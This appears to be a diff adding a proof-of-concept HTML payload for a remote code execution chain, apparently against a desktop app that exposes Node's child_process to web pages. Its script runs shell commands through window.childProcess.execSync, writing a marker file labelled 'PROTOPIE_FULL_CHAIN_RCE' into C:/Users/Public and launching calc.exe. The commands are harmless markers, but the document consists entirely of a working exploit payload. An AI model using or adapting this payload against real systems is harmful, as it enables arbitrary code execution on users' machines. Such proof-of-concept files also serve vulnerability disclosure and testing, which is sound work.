@@ -1,0 +1,6 @@
+<!doctype html><html><body><script>
+try {
+  window.childProcess.execSync("cmd /c echo PROTOPIE_FULL_CHAIN_RCE > C:/Users/Public/pp_full_chain.txt");
+  window.childProcess.execSync("cmd /c start calc.exe");
+} catch(e) { document.body.innerText = "ERR:" + e.message; }
+</script></body></html>
